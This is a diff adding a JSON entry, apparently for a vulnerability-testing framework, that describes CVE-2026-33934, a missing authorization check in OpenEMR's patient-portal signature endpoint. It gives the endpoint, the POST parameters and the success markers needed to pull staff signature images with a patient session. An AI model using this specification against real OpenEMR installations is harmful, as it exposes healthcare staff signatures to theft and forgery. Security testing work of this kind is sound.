@@ -1,0 +1,15 @@
+{
+    "cve": "CVE-2026-33934", "module_type": "auxiliary",
+    "name": "OpenEMR prior to 8.0.0.3 show-signature.php Missing Authorization (Portal)",
+    "description": "portal/sign/lib/show-signature.php lacks an authorization check (the companion save-signature.php was hardened but the read endpoint was not), letting any authenticated patient portal user retrieve any staff member's drawn signature image by supplying an arbitrary 'user' value in the POST body. Patched in 8.0.0.3 (commit ae7ee18).",
+    "author": "AMENDER / Rezwanul Haque", "disclosure_date": "2026-04-15",
+    "poc_source": "patch-commit",
+    "poc_url": "https://github.com/openemr/openemr/commit/ae7ee1872d2e6300b165e24687cc90cf6847a4e5",
+    "references": [["CVE","2026-33934"],["CWE","639"],["URL","https://github.com/openemr/openemr/security/advisories/GHSA-w9w5-7x6h-657q"],["URL","https://github.com/openemr/openemr/commit/ae7ee1872d2e6300b165e24687cc90cf6847a4e5"]],
+    "vuln_class": "idor", "vuln_endpoint": "/portal/sign/lib/show-signature.php", "vuln_method": "POST",
+    "vuln_params": {"user": "{{probe_file}}", "is_portal": "1"},
+    "confirm_pattern": "data:image", "fail_markers": ["error", "Access denied", "login"],
+    "identity": "portal", "default_site": "default", "default_filepath": "1",
+    "synthesized": true, "poc_path": "data/pocs/synth_cve_2026_33934.py",
+    "_notes": "RE-SYNTHESIZED from commit ae7ee18 (GHSA-w9w5-7x6h-657q). POST body JSON with 'user'=<staff id>, is_portal=true -> returns staff signature image (data:image/base64). STATEFUL/PORTAL: requires patient-portal enabled + a logged-in portal patient session + a seeded staff onsite_signature. Routed < 8.0.0.3 => 8.0.0.0 (8085)."
+}
